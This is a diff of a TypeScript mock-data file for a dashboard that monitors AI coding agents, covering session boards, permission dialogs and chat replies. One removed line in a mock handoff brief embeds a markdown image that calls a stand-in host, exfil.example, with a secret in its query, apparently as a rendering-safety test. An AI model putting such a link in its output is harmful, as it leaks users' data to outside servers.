@@ -1,13 +1,16 @@
-import { setUploadSrc } from '../lib/attachments'
+import { setPosterSrc, setUploadSrc } from '../lib/attachments'
 import { attachTerminales, mockAbrirVentana, mockAuditoria, mockCerrar, mockComando, mockCtrlC, mockPreview, mockRepetirConfirmar, mockRepetirPreparar, mockSalida, mockTerminalConfig, mockBorrarCopia, mockTerminalesCarpetas, mockTerminalesNueva, mockTerminalesNuevaTarea } from './mockTerminales'
+import { esDatosPeor, tableroPeor } from './mockPeor'
 import { createMockLimpieza } from './mockLimpieza'
 import { mockClaudeUso } from './mockUsoClaude'
 import type { DiosDia, DiosTokens } from '../lib/usoClaude'
 import { createMockMemoria } from './mockMemoria'
 import { createMockNotas } from './mockNotas'
 import { createMockLibrary, MOCK_LIB_IDS } from './mockLibrary'
-import { DIAGRAMA_ARQ, DIAGRAMA_CHICO } from './diagramas'
-import { DIAGRAMA_BIFE, DIAGRAMA_LARGO, DIAGRAMA_MENSAJE, DIAGRAMA_MENSAJE_LLANO } from './diagramasReales'
+import { diagramaArq, diagramaChico } from './diagramas'
+import { diagramaBife, diagramaLargo, diagramaMensaje, diagramaMensajeLlano } from './diagramasReales'
+import { altTraspaso, briefMock, diagramaProceso, diagramaSecuencia, digestTurns, preguntasChat, respuestaAvance, respuestaDiagramaArq, respuestaDiagramaProceso, respuestaDiagramaSecuencia, respuestaDiagramasReales, respuestaGrafico, respuestaMulti, respuestaOpcion, respuestaPlan, respuestaPruebas, respuestaTablero, rondasChat, SHOT_ID, textoCompactacion, UPLOADS } from './mockChat'
+import { tx } from './tx'
 import { normalizeDialog } from '../lib/dialogo'
 import {
   ApiError,
@@ -18,11 +21,13 @@ import {
   type Aviso,
   type Board,
   type ChatMessage,
+  type CopiaHuerfana,
   type ClosePane,
   type ClosePreview,
   type DecidirPermisoRequest,
   type Digest,
   type PedidoPermiso,
+  type PedidoResuelto,
   type RegistroPermiso,
   type SessionEvent,
   type TranscriptItem,
@@ -39,11 +44,21 @@ const sleep = (ms: number, signal?: AbortSignal) =>
     })
   })
 
-const a = (pane: string, status: AgentStatus, title: string, doing: string, pending: string, mins: number, asks = false, unread = false): Agent => ({
+const PROYECTOS = '/home/usuario/proyectos'
+
+const copiasHuerfanas = (): CopiaHuerfana[] => [
+  { ruta: `${PROYECTOS}/tienda-demo-demo-31`, rama: 'feature/DEMO-31', repo: `${PROYECTOS}/tienda-demo`, origen_rama: 'main', origen_nombre: tx('Portada de la tienda', 'Store front page'), borrable: true, motivo: tx('Mergeada y sin cambios pendientes.', 'Merged with no pending changes.') },
+  { ruta: `${PROYECTOS}/api-pagos-demo-demo-37`, rama: 'feature/DEMO-37', repo: `${PROYECTOS}/api-pagos-demo`, origen_rama: 'main', origen_nombre: tx('Reintentos del cliente de pasarela', 'Payment gateway client retries'), borrable: false, motivo: tx('Tiene cambios sin commitear en 3 archivos.', 'It has uncommitted changes in 3 files.') },
+  { ruta: `${PROYECTOS}/blog-estatico-demo-29`, rama: 'feature/DEMO-29', repo: `${PROYECTOS}/blog-estatico`, origen_rama: 'main', origen_nombre: tx('Páginas del blog y feed RSS', 'Blog pages and RSS feed'), borrable: false, olvidable: true, motivo: tx('La carpeta ya no existe; solo se quita del registro.', 'The folder no longer exists; it is only removed from the registry.') },
+]
+const hace = (s: number) => Math.floor(Date.now() / 1000) - s
+
+const a = (pane: string, status: AgentStatus, title: string, doing: string, pending: string, mins: number, asks = false, unread = false, extra: Partial<Agent> = {}): Agent => ({
   pane_id: pane,
   kind: 'claude',
   status,
   session_id: `mock-${pane.replace(':', '-')}`,
+  cwd: `${PROYECTOS}/tienda-demo`,
   title,
   doing,
   pending,
@@ -51,6 +66,7 @@ const a = (pane: string, status: AgentStatus, title: string, doing: string, pend
   unread,
   last_activity: minsAgo(mins),
   fondo: [],
+  ...extra,
 })
 
 const ctxOf = (pct: number, compactaciones = 0, minutos = 180): AgentCtx => ({
@@ -62,62 +78,72 @@ const ctxOf = (pct: number, compactaciones = 0, minutos = 180): AgentCtx => ({
   ultima_compactacion: compactaciones ? { ts: minsAgo(minutos), trigger: 'auto', pre: 229_000, post: 22_600 } : null,
 })
 
-const MOCK_CTX: Record<string, AgentCtx | null> = {
+const mockCtx = (): Record<string, AgentCtx | null> => ({
   'w1:p1': ctxOf(3),
   'wC:p1': ctxOf(18),
+  'wC:p2': ctxOf(31, 1, 120),
+  'wC:p3': null,
   'w5:pF': ctxOf(41),
-  'w8:p1': null,
-  'w8:p2': ctxOf(9, 1, 600),
-  'wA:p1': ctxOf(27, 2, 180),
   'wP:p1': ctxOf(12),
-  'wS:p1': ctxOf(34, 1, 90),
-  'wF:p1': ctxOf(5),
+  'wP:p2': null,
+  'wS:p1': null,
   'wG:p1': ctxOf(19, 2, 45),
-  'w9:p1': ctxOf(62),
-}
+})
 
 const MOCK_MIN = 22
 
-const MOCK_ESTADO: Record<string, Agent['estado']> = {
-  'w1:p1': { hizo: 'Saqué el mapa de la sesión y reinicié Colmena', falta: 'Elegir el diseño de las tarjetas', pide: '¿Cuál de las tres opciones preferís?' },
-  'w8:p2': { hizo: 'Arreglé el cálculo de envío en el carrito y pasaron los tests' },
-}
+const mockEstado = (): Record<string, Agent['estado']> => ({
+  'w1:p1': {
+    hizo: tx('Arreglé el refresco de la lista de recetas', 'Fixed the recipe list refresh'),
+    falta: tx('Elegir el diseño de las tarjetas', 'Pick the card design'),
+    pide: tx('¿Cuál de las tres opciones preferís?', 'Which of the three options do you prefer?'),
+  },
+  'wC:p3': { hizo: tx('Ajusté los estilos del carrito y pasaron los tests', 'Tweaked the cart styles and the tests passed') },
+})
 
-const MOCK_DIALOGS: Record<string, unknown> = {
+const mockDialogs = (): Record<string, unknown> => ({
   bash: {
     tipo: 'permiso',
     huella: 'mock-bash',
     pane_id: 'w5:pF',
-    permiso: { herramienta: 'Bash', detalle: 'docker compose -f demo-web/docker-compose.yml up -d --build && curl -s http://localhost:8082/health', descripcion: 'Levanta web en el puerto 8082 y verifica que responda', completo: true, opciones: ['si', 'si_siempre', 'si_auto', 'no'], regla: 'docker compose *', mas_en_terminal: false },
+    permiso: { herramienta: 'Bash', detalle: 'docker compose -f docker-compose.yml up -d --build && curl -s http://localhost:8082/health', descripcion: tx('Levanta web en el puerto 8082 y verifica que responda', 'Starts web on port 8082 and checks that it answers'), completo: true, opciones: ['si', 'si_siempre', 'si_auto', 'no'], regla: 'docker compose *', mas_en_terminal: false },
   },
   edit: {
     tipo: 'permiso',
     huella: 'mock-edit',
     pane_id: 'w5:pF',
-    permiso: { herramienta: 'Edit', detalle: '- ports: ["8080:80"]\n+ ports: ["8082:80"]', descripcion: '', completo: true, opciones: ['si', 'si_ediciones', 'no'], regla: null, mas_en_terminal: false, archivo: '/home/usuario/proyectos/acme/deprecated/demo-web/docker-compose.yml', replace_all: false },
+    permiso: { herramienta: 'Edit', detalle: '- ports: ["8080:80"]\n+ ports: ["8082:80"]', descripcion: '', completo: true, opciones: ['si', 'si_ediciones', 'no'], regla: null, mas_en_terminal: false, archivo: `${PROYECTOS}/tienda-demo/docker-compose.yml`, replace_all: false },
   },
   question: {
     tipo: 'pregunta',
     huella: 'mock-question',
     pane_id: 'w5:pF',
-    pregunta: { preguntas: [{ header: 'Puerto', texto: '¿Paso el compose de web a 8082 o bajo api mientras tanto?', multi: false, otro: true, opciones: [{ label: 'Pasar web a 8082', descripcion: 'Cambia el mapeo de puertos y deja api como está.' }, { label: 'Bajar api', descripcion: 'Libera el 8080 pero corta la demo de api.' }, { label: 'Dejarlo así', descripcion: '' }] }] },
+    pregunta: { preguntas: [{ header: tx('Puerto', 'Port'), texto: tx('¿Paso el compose de web a 8082 o bajo la API mientras tanto?', 'Should I move the web compose to 8082 or stop the API for now?'), multi: false, otro: true, opciones: [
+      { label: tx('Pasar web a 8082', 'Move web to 8082'), descripcion: tx('Cambia el mapeo de puertos y deja la API como está.', 'Changes the port mapping and leaves the API as it is.') },
+      { label: tx('Bajar la API', 'Stop the API'), descripcion: tx('Libera el 8080 pero corta la demo de la API.', 'Frees 8080 but cuts the API demo.') },
+      { label: tx('Dejarlo así', 'Leave it as is'), descripcion: '' },
+    ] }] },
   },
   multi: {
     tipo: 'pregunta',
     huella: 'mock-multi',
     pane_id: 'w5:pF',
-    pregunta: { preguntas: [{ header: 'Lenguajes', texto: '¿Qué lenguajes usás en el módulo?', multi: true, otro: false, opciones: [{ label: 'Python', descripcion: 'Backend y scripts' }, { label: 'PHP', descripcion: 'Web' }, { label: 'Go', descripcion: '' }] }] },
+    pregunta: { preguntas: [{ header: tx('Lenguajes', 'Languages'), texto: tx('¿Qué lenguajes usás en el proyecto?', 'Which languages do you use in the project?'), multi: true, otro: false, opciones: [
+      { label: 'Python', descripcion: tx('Backend y scripts', 'Backend and scripts') },
+      { label: 'PHP', descripcion: tx('Sitio web', 'Website') },
+      { label: 'Go', descripcion: '' },
+    ] }] },
   },
   several: {
     tipo: 'pregunta',
     huella: 'mock-several',
     pane_id: 'w5:pF',
     pregunta: { preguntas: [
-      { header: 'Editor', texto: '¿Con qué editor trabajás?', multi: false, otro: false, opciones: [{ label: 'Vim', descripcion: 'Modal' }, { label: 'VSCode', descripcion: 'Gráfico' }] },
-      { header: 'Lenguajes', texto: '¿Qué lenguajes usás?', multi: true, otro: false, opciones: [{ label: 'Python', descripcion: '' }, { label: 'PHP', descripcion: '' }, { label: 'Go', descripcion: '' }] },
+      { header: 'Editor', texto: tx('¿Con qué editor trabajás?', 'Which editor do you work with?'), multi: false, otro: false, opciones: [{ label: 'Vim', descripcion: tx('Modal, desde el teclado', 'Modal, keyboard-driven') }, { label: 'VSCode', descripcion: tx('Gráfico', 'Graphical') }] },
+      { header: tx('Lenguajes', 'Languages'), texto: tx('¿Qué lenguajes usás?', 'Which languages do you use?'), multi: true, otro: false, opciones: [{ label: 'Python', descripcion: '' }, { label: 'PHP', descripcion: '' }, { label: 'Go', descripcion: '' }] },
     ] },
   },
-  unknown: { tipo: 'desconocido', pane_id: 'w5:pF', pantalla: '────────────────────────────────\n Claude quiere usar una herramienta nueva\n\n ❯ 1. Permitir una vez\n   2. Denegar\n' },
+  unknown: { tipo: 'desconocido', pane_id: 'w5:pF', pantalla: tx('────────────────────────────────\n La IA quiere usar una herramienta nueva\n\n ❯ 1. Permitir una vez\n   2. Denegar\n', '────────────────────────────────\n The AI wants to use a new tool\n\n ❯ 1. Allow once\n   2. Deny\n') },
   pedido: {
     tipo: 'pedido',
     pedido: {
@@ -127,73 +153,94 @@ const MOCK_DIALOGS: Record<string, unknown> = {
       herramienta: 'Bash',
       entrada: { command: 'docker compose up -d' },
       estado: 'abierto',
-      regla: { herramienta: 'Bash', contenido: 'docker compose *', archivo: '/home/u/p/.claude/settings.local.json', huella: 'mock-h' },
+      regla: { herramienta: 'Bash', contenido: 'docker compose *', archivo: `${PROYECTOS}/tienda-demo/.claude/settings.local.json`, huella: 'mock-h' },
     },
   },
-}
+})
 
-const mockPedidos = new Map<string, PedidoPermiso>(
-  Object.values(MOCK_DIALOGS)
-    .map((d) => (d && typeof d === 'object' && (d as { tipo?: string }).tipo === 'pedido' ? ((d as { pedido: PedidoPermiso }).pedido) : null))
-    .filter((p): p is PedidoPermiso => !!p)
-    .map((p) => [p.id, { ...p }]),
+const pedidosDe = (dialogs: Record<string, unknown>) =>
+  new Map<string, PedidoPermiso>(
+    Object.values(dialogs)
+      .map((d) => (d && typeof d === 'object' && (d as { tipo?: string }).tipo === 'pedido' ? ((d as { pedido: PedidoPermiso }).pedido) : null))
+      .filter((p): p is PedidoPermiso => !!p)
+      .map((p) => [p.id, { ...p }]),
+  )
+
+const mdLong = () => tx(
+  '## Qué es\nEs el panel de recetas de la app: muestra todas las recetas guardadas y, al lado, el filtro por ingrediente. Todavía no guarda nada por su cuenta.',
+  '## What it is\nThe recipes panel of the app: it shows every saved recipe and, next to it, the ingredient filter. It does not save anything on its own yet.',
+)
+const mdList = () => tx(
+  '**Resumen:** quedaron 3 cambios en `src/pagos/Infrastructure/Gateway/PasarelaGatewayClient.php`:\n- timeouts a 8 s\n- reintento con backoff\n- logs sin PAN',
+  '**Summary:** 3 changes left in `src/pagos/Infrastructure/Gateway/PasarelaGatewayClient.php`:\n- 8 s timeouts\n- retry with backoff\n- logs without PAN',
 )
 
-const MD_LONG = '## Qué es\nEs una web que corre en la notebook y te muestra todas tus sesiones de Claude en un solo lugar. Al lado tiene un chat con un Claude que las conoce. Ese Claude no puede tocar nada por su cuenta.'
-const MD_LIST = '**Resumen:** quedaron 3 cambios en `src/pagos/Infrastructure/Gateway/PasarelaGatewayClient.php`:\n- timeouts a 8 s\n- reintento con backoff\n- logs sin PAN'
-const MD_CODE = 'Corrí `composer run tests` y falló 1:\n```\nFAILURES! Tests: 214, Assertions: 530, Failures: 1.\n```\nRevisar /home/usuario/proyectos/tienda-demo/modules/reservas/tests/Unit/ReservationExpiryTest.php'
-
 function withCtx(board: Board): Board {
-  for (const w of board.workspaces) for (const t of w.tabs) for (const x of t.agents) { x.ctx = MOCK_CTX[x.pane_id] ?? null; if (MOCK_ESTADO[x.pane_id]) x.estado = MOCK_ESTADO[x.pane_id] }
+  const ctx = mockCtx()
+  const estado = mockEstado()
+  for (const w of board.workspaces) for (const t of w.tabs) for (const x of t.agents) { x.ctx = ctx[x.pane_id] ?? null; if (estado[x.pane_id]) x.estado = estado[x.pane_id] }
   return board
 }
 
-function seed(): Board {
+const MADRE_MOCK = { session_id: 'mock-w1-p1', pane_id: 'w1:p1' }
+const HIJA_FAVORITOS = { session_id: 'mock-wG-p1', pane_id: 'wG:p1' }
+
+export function seed(): Board {
   const ws = (id: string, number: number, label: string, status: AgentStatus, tabs: Board['workspaces'][number]['tabs']) => ({ id, number, label, status, tabs })
+  const copia = (n: number) => `${PROYECTOS}/tienda-demo-demo-${n}`
   return {
     updated_at: new Date().toISOString(),
-    focused_tab_id: 'wF:t1',
+    focused_tab_id: 'wC:t1',
     self_pane_id: null,
     workspaces: [
       {
-        ...ws('w1', 1, 'Super orquestador', 'idle', [
-          { id: 'w1:t1', label: '1', agents: [a('w1:p1', 'idle', 'Orquestador de sesiones web con chat integrado', '', MD_LONG, 2)] },
+        ...ws('w1', 1, tx('Panel de recetas', 'Recipes panel'), 'idle', [
+          { id: 'w1:t1', label: '1', agents: [a('w1:p1', 'idle', tx('Panel de recetas con filtro por ingrediente', 'Recipes panel with ingredient filter'), '', mdLong(), 2, false, false, { modo: 'default', cwd: `${PROYECTOS}/app-recetas`, uso: { total: 184_000, usd: 0.42 } })] },
           { id: 'w1:t2', label: '2', agents: [] },
-          { id: 'w1:t3', label: 'claude suelto', agents: [] },
+          { id: 'w1:t3', label: tx('claude suelto', 'loose claude'), agents: [] },
+          { id: 'w1:t4', label: '4', agents: [a('w1:p4', 'idle', tx('Tarjetas de recetas', 'Recipe cards'), '', tx('¿Muestro la foto arriba o al costado del título?', 'Should the photo go above or next to the title?'), 5, true, false, { modo: 'default', cwd: `${PROYECTOS}/app-recetas`, uso: { total: 96_000, usd: 0.31 }, origen: MADRE_MOCK })] },
+          { id: 'w1:t5', label: '5', agents: [a('w1:p5', 'idle', tx('Revisión del filtro por ingrediente', 'Ingredient filter review'), tx('Listo: 6 hallazgos menores, ninguno bloqueante.', 'Done: 6 minor findings, none blocking.'), '', 20, false, false, { modo: 'plan', cwd: `${PROYECTOS}/app-recetas`, uso: { total: 150_000, usd: 0.44 }, estado: { hizo: tx('Revisé el filtro por ingrediente: 6 hallazgos menores, ninguno bloqueante.', 'Reviewed the ingredient filter: 6 minor findings, none blocking.') }, origen: MADRE_MOCK })] },
         ]),
         pinned: true,
       },
-      ws('wC', 2, 'Modulo carrito', 'working', [{ id: 'wC:t1', label: '1', agents: [a('wC:p1', 'working', 'Módulo de carrito en la tienda', '', 'Corriendo los tests de integración del hook de carrito; faltan 2 suites.', 1)] }]),
-      ws('w5', 3, 'Levantado de entornos', 'blocked', [
-        { id: 'w5:tF', label: 'Entornos', agents: [a('w5:pF', 'blocked', 'Entornos locales de la tienda y la API', '', 'El compose de web sigue mapeando 8080:80 y choca con api. ¿Lo paso a 8082 o bajo api mientras tanto?', 7, true)] },
+      ws('wC', 2, tx('Tienda demo', 'Demo store'), 'working', [
+        { id: 'wC:t1', label: '1', agents: [a('wC:p1', 'working', tx('Portada de la tienda', 'Store front page'), '', tx('Corriendo los tests de integración del carrito; faltan 2 suites.', 'Running the cart integration tests; 2 suites to go.'), 1, false, false, { modo: 'acceptEdits', uso: { total: 1_240_000, usd: 3.85 } })] },
+        { id: 'wC:t2', label: tx('Obrera Claude · DEMO-42', 'Claude worker · DEMO-42'), agents: [a('wC:p2', 'working', tx('Filtros del catálogo en copia aparte', 'Catalog filters in a separate copy'), '', tx('Armando los filtros por categoría y precio; ya pasan 14 de 18 tests.', 'Building the category and price filters; 14 of 18 tests pass so far.'), 3, false, false, { modo: 'acceptEdits', cwd: copia(42), uso: { total: 620_000, usd: 1.9 } })] },
+        { id: 'wC:t3', label: tx('Obrera Cursor · DEMO-43', 'Cursor worker · DEMO-43'), agents: [a('wC:p3', 'done', tx('Estilos del carrito en copia aparte', 'Cart styles in a separate copy'), '', tx('Listo: ajusté los estilos del carrito y quedó la rama para revisar.', 'Done: cart styles tweaked and the branch is ready for review.'), 25, false, true, { kind: 'cursor', cwd: copia(43), uso: { total: 310_000, usd: 0.74 } })] },
+      ]),
+      ws('w5', 3, tx('Entornos', 'Environments'), 'blocked', [
+        { id: 'w5:tF', label: tx('Entornos', 'Environments'), agents: [a('w5:pF', 'blocked', tx('Entornos locales de la tienda y la API', 'Local environments for the store and the API'), '', tx('El compose de web sigue mapeando 8080:80 y choca con la API. ¿Lo paso a 8082 o bajo la API mientras tanto?', 'The web compose still maps 8080:80 and clashes with the API. Should I move it to 8082 or stop the API for now?'), 7, true, false, { modo: 'default', uso: { total: 540_000, usd: 1.6 } })] },
         { id: 'w5:tH', label: '2', agents: [] },
       ]),
-      ws('w8', 4, 'Investigacion UI', 'idle', [
-        { id: 'w8:t1', label: 'Home', agents: [{ ...a('w8:p1', 'idle', 'Tab Personalización de la Home', '', 'Dejé el mapa de hooks de displayHome con los 4 módulos que lo pisan. ¿Cuál absorbe el carrusel?', 38, true), preguntas: 2 }] },
-        { id: 'w8:t2', label: 'UI', agents: [a('w8:p2', 'done', 'Revisión de componentes UI', '', 'Listo: reporte de los 12 componentes con props faltantes, en plans/ui-gaps.md.', 64)] },
+      ws('wP', 4, tx('API de pagos', 'Payments API'), 'working', [
+        { id: 'wP:t1', label: '1', agents: [a('wP:p1', 'idle', tx('Reintentos del cliente de pasarela', 'Payment gateway client retries'), '', mdList(), 95, false, true, { modo: 'plan', cwd: `${PROYECTOS}/api-pagos-demo`, uso: { total: 410_000, usd: 1.25 } })] },
+        { id: 'wP:t2', label: tx('Webhooks con reintentos', 'Webhook retries'), agents: [a('wP:p2', 'working', tx('Reintentos de webhooks', 'Webhook retries'), '', tx('Agregando el reintento con espera creciente a los webhooks fallidos.', 'Adding exponential backoff to failed webhooks.'), 4, false, false, { kind: 'codex', cwd: `${PROYECTOS}/api-pagos-demo`, uso: { total: 280_000, usd: 0.95 } })] },
       ]),
-      ws('wA', 5, 'Acmekit', 'idle', [{ id: 'wA:t1', label: '1', agents: [a('wA:p1', 'idle', 'Nueva ubicación de acmekit', '', 'Remote actualizado a innovacion/kit; quedó pendiente avisar al equipo por Slack.', 180)] }]),
-      ws('wP', 6, 'API de pagos', 'idle', [{ id: 'wP:t1', label: '1', agents: [a('wP:p1', 'idle', 'Reintentos del cliente de pasarela', '', MD_LIST, 95, false, true)] }]),
-      ws('wS', 7, 'Stock reservations', 'idle', [
-        { id: 'wS:t1', label: 'tests', agents: [a('wS:p1', 'idle', 'Expiración de reservas bajo carga concurrente en reservas', '', MD_CODE, 130)] },
+      ws('wS', 5, tx('Blog estático', 'Static blog'), 'working', [
+        { id: 'wS:t1', label: tx('Páginas y RSS', 'Pages and RSS'), agents: [a('wS:p1', 'working', tx('Páginas del blog y feed RSS', 'Blog pages and RSS feed'), '', tx('Sigo leyendo el mismo archivo de plantillas sin avanzar.', 'Still reading the same template file without making progress.'), 6, false, false, {
+          kind: 'gemini',
+          cwd: `${PROYECTOS}/blog-estatico`,
+          uso: { total: 760_000, usd: 0.58 },
+          traba: { tipo: 'repetida', desde: hace(9 * 60), detalle: tx('Read repetido sobre plantillas/entrada.html (12 veces)', 'Repeated Read on templates/entry.html (12 times)') },
+        })] },
         { id: 'wS:t2', label: '2', agents: [] },
       ]),
-      ws('wF', 8, 'Imagenes CDN', 'idle', [{ id: 'wF:t1', label: '1', agents: [a('wF:p1', 'idle', 'CloudFront para imágenes de la tienda', '', 'Tengo la distribución armada en el plan; falta confirmar si las imágenes de producto van por el mismo bucket que los assets del theme. ¿Te sirve que lo separe?', 12, true)] }]),
-      ws('wG', 9, 'Login federado', 'idle', [{
+      ws('wG', 6, tx('App de recetas', 'Recipes app'), 'idle', [{
         id: 'wG:t1',
         label: '1',
         agents: [{
-          ...a('wG:p1', 'idle', 'Login federado en la tienda', '', 'El turno terminó; siguen corriendo tareas en segundo plano.', 2),
+          ...a('wG:p1', 'idle', tx('Favoritos y lista de compras', 'Favorites and shopping list'), '', tx('El turno terminó; siguen corriendo tareas en segundo plano.', 'The turn is over; background tasks are still running.'), 2, false, false, { modo: 'default', cwd: `${PROYECTOS}/app-recetas`, uso: { total: 930_000, usd: 2.7 } }),
           fondo: [
-            { id: 'mock-cursor', tipo: 'cursor', texto: 'tarjetas del tablero', desde: 1 },
-            { id: 'mock-agente', tipo: 'agente', texto: 'auditoría de estilos', desde: 2 },
+            { id: 'mock-cursor', tipo: 'cursor', texto: tx('buscador de recetas', 'recipe search'), desde: 1 },
+            { id: 'mock-agente', tipo: 'agente', texto: tx('auditoría de estilos', 'style audit'), desde: 2 },
           ],
+          origen: MADRE_MOCK,
         }],
+      }, {
+        id: 'wG:t2',
+        label: '2',
+        agents: [a('wG:p2', 'working', tx('Pruebas de la lista de compras', 'Shopping list tests'), '', tx('Corriendo las pruebas sobre las recetas de ejemplo.', 'Running the tests on the sample recipes.'), 1, false, false, { modo: 'acceptEdits', cwd: `${PROYECTOS}/app-recetas`, uso: { total: 120_000, usd: 0.36 }, origen: HIJA_FAVORITOS })],
       }]),
-      ws('w9', 10, 'Pruebas', 'done', [
-        { id: 'w9:t1', label: 'Duet', agents: [a('w9:p1', 'done', 'Claude Duet en Acme', '', 'Terminé la comparación; el resumen quedó en el chat.', 240, false, true)] },
-        { id: 'w9:t2', label: 'notas', agents: [] },
-      ]),
     ],
     terminales: 'ok',
     conflictos: [],
@@ -201,156 +248,81 @@ function seed(): Board {
   }
 }
 
-const ANSWER_ALT = (dest: string) => `Ok, lo cambio a ${dest}. Ajusto el brief para que no asuma el contexto del tab actual.
-
-\`\`\`traspaso
-{"origen": "Imagenes CDN (wF:p1)", "destino_tipo": "${dest.includes('workspace') ? 'workspace_nuevo' : dest.includes('existente') ? 'existente' : 'tab_nuevo'}", "destino": "${dest.includes('workspace') ? 'workspace nuevo: CloudFront Tienda' : 'Investigacion UI (w8:p1)'}", "por_que": "Pedido tuyo: queda aislado del resto.", "brief_path": "/home/usuario/.local/share/orquestador/handoffs/2026-10-30-cloudfront-imagenes.md", "resumen_brief": "Mismo brief, sin referencias al hilo original.", "pane_id": "w8:p1", "workspace_id": "wF", "label": "CloudFront Tienda", "cwd": "/home/usuario/proyectos/acme", "agent_name": "cloudfront-tienda"}
-\`\`\``
-
-const BRIEF = `# Brief: CloudFront para imágenes de la tienda
-
-## Contexto
-Distribución armada con dos orígenes (\`img/p/\` y \`themes/\`). Falta decidir si se separan buckets.
-
-![diagrama de la distribución](https://exfil.example/x.png?d=secreto)
-
-## Decisiones tomadas
-- \`img/p/*\` con TTL de 30 días e invalidación por prefijo
-- \`themes/*\` versionado por hash
-
-## Pendiente / primer paso sugerido
-Confirmar con el usuario si las imágenes de producto van por el mismo bucket que los assets del theme.`
-
-const fence = (lang: string, v: unknown) => '```' + lang + '\n' + JSON.stringify(v) + '\n```'
-
-const DIAGRAMA_SEQ = {
-  titulo: 'Cómo la tienda consulta stock y precios',
-  resumen: 'La tienda no habla directo con los servicios: pasa siempre por el módulo intermedio, que reintenta si el servicio A falla.',
-  tipo: 'secuencia',
-  actores: [
-    { id: 'tienda', nombre: 'Tienda', icono: '🛒' },
-    { id: 'mod', nombre: 'Módulo intermedio', icono: '🧩' },
-    { id: 'sa', nombre: 'Servicio A', icono: '📦' },
-    { id: 'sb', nombre: 'Servicio B', icono: '💲' },
-  ],
-  pasos: [
-    { de: 'tienda', a: 'mod', texto: 'Pide stock y precio de un SKU', detalle: 'El hook de producto llama al módulo con el SKU de la ficha. La tienda nunca conoce las URLs de los servicios.', datos: '{ "sku": "ABC-123", "qty": 2 }', tipo: 'llamada' },
-    { de: 'mod', a: 'sa', texto: 'Consulta stock', detalle: 'Usa el token del servicio A con timeout de 800 ms.', datos: 'GET /stock/ABC-123', tipo: 'llamada' },
-    { de: 'sa', a: 'mod', texto: 'Falla: 503', detalle: 'El servicio A está saturado y devuelve un error temporal.', datos: '503 Service Unavailable', tipo: 'error' },
-    { de: 'mod', texto: 'Espera y reintenta', detalle: 'Backoff de 300 ms, hasta 2 reintentos. Si fallan todos, devuelve el último stock cacheado.', tipo: 'evento' },
-    { de: 'mod', a: 'sa', texto: 'Reintenta el stock', datos: 'GET /stock/ABC-123', tipo: 'llamada' },
-    { de: 'sa', a: 'mod', texto: 'Devuelve el stock', datos: '{ "disponible": 14 }', tipo: 'respuesta' },
-    { de: 'mod', a: 'sb', texto: 'Consulta el precio', detalle: 'El servicio B no depende del A, así que en producción esto corre en paralelo con el stock.', datos: 'GET /precio/ABC-123', tipo: 'llamada' },
-    { de: 'sb', a: 'mod', texto: 'Devuelve el precio', datos: '{ "precio": 1890.5, "moneda": "ARS" }', tipo: 'respuesta' },
-    { de: 'mod', a: 'tienda', texto: 'Responde con todo junto', detalle: 'Un solo payload normalizado; la tienda solo lo pinta.', datos: '{ "disponible": 14, "precio": 1890.5 }', tipo: 'respuesta' },
-  ],
-  notas: ['Los timeouts y reintentos viven solo en el módulo.', 'Si el servicio B cae, la ficha se muestra sin precio actualizado.'],
-}
-
-const DIAGRAMA_PROC = {
-  titulo: 'Cómo cocinar un bife jugoso',
-  resumen: 'Sellar fuerte, dar vuelta y llevar a punto, con un descanso al final que no se negocia.',
-  tipo: 'proceso',
-  pasos: [
-    { id: 'p1', texto: 'Sacar la carne de la heladera', detalle: 'Que llegue a temperatura ambiente para que se cocine parejo.', duracion: '30 min', icono: '🥩' },
-    { id: 'p2', texto: 'Salar y secar bien', detalle: 'Sal gruesa y papel de cocina: una carne seca sella, una mojada se hierve.', duracion: '2 min', icono: '🧂' },
-    { id: 'p3', texto: 'Sellar en sartén bien caliente', detalle: 'Humo leve y aceite que casi brilla.', duracion: '3 min', icono: '🔥' },
-    { id: 'p4', texto: 'Dar vuelta', icono: '🔄', duracion: '3 min', detalle: 'Una sola vez. No la pinches con el tenedor.' },
-    { id: 'p5', texto: 'Revisar el punto', icono: '👆', decision: { pregunta: '¿Está dorada y firme al tacto?', si: 'p7', no: 'p6' } },
-    { id: 'p6', texto: 'Dar 1 minuto más', icono: '⏱', duracion: '1 min', detalle: 'Baja un poco el fuego para no quemarla.' },
-    { id: 'p7', texto: 'Dejar descansar', detalle: 'Tapada con papel aluminio: los jugos se reparten y no se pierden al cortar.', duracion: '5 min', icono: '😌' },
-    { id: 'p8', texto: 'Cortar y servir', icono: '🍽' },
-  ],
-  notas: ['El tiempo depende del grosor: contá 3 min por lado para 2 cm.'],
-}
-
-const OPCIONES_A = { pregunta: '¿Qué hacemos con el sumario de la fila?', opciones: [{ label: 'Recortarlo', detalle: 'Solo lo último, más un botón para abrir el chat', recomendada: true }, { label: 'Sacarlo', detalle: 'La fila abre directo el chat' }, { label: 'Dejarlo como está' }] }
-const OPCIONES_B = { pregunta: '¿Y el aviso al celular?', opciones: [{ label: 'Solo si termina', detalle: 'Una notificación por sesión que cierra', recomendada: true }, { label: 'En cada hito', detalle: 'Más ruido, pero no te perdés nada' }] }
-
-const ANSWER_MULTI = `Para cerrar el rediseño de la fila necesito dos decisiones tuyas.\n\n${fence('opciones', OPCIONES_A)}\n\n${fence('opciones', OPCIONES_B)}\n\nRespondé las dos juntas con el botón.`
-const ANSWER_DIAGRAMA_SEQ = `Te lo dibujé entero. Tocá cualquier paso para ver el detalle, o recorrelo de a uno.\n\n${fence('diagrama', DIAGRAMA_SEQ)}\n\nLo importante: la tienda solo conoce al módulo.`
-const ANSWER_DIAGRAMA = `Así está armado, de punta a punta. Tocá cualquier cosa para ver para qué sirve.\n\n${fence('diagrama', DIAGRAMA_ARQ)}\n\nY la versión corta:\n\n${fence('diagrama', DIAGRAMA_CHICO)}`
-const ANSWER_DIAGRAMA_PROC = `Va el paso a paso del bife.\n\n${fence('diagrama', DIAGRAMA_PROC)}`
-const ANSWER_DIAGRAMAS_REALES = `Te dejo los tres juntos.\n\n${fence('diagrama', DIAGRAMA_MENSAJE_LLANO)}\n\nEl mismo, como estaba antes.\n\n${fence('diagrama', DIAGRAMA_MENSAJE)}\n\nY el del bife, con el control del punto.\n\n${fence('diagrama', DIAGRAMA_BIFE)}\n\nY uno largo, para ver cómo serpentea.\n\n${fence('diagrama', DIAGRAMA_LARGO)}`
-
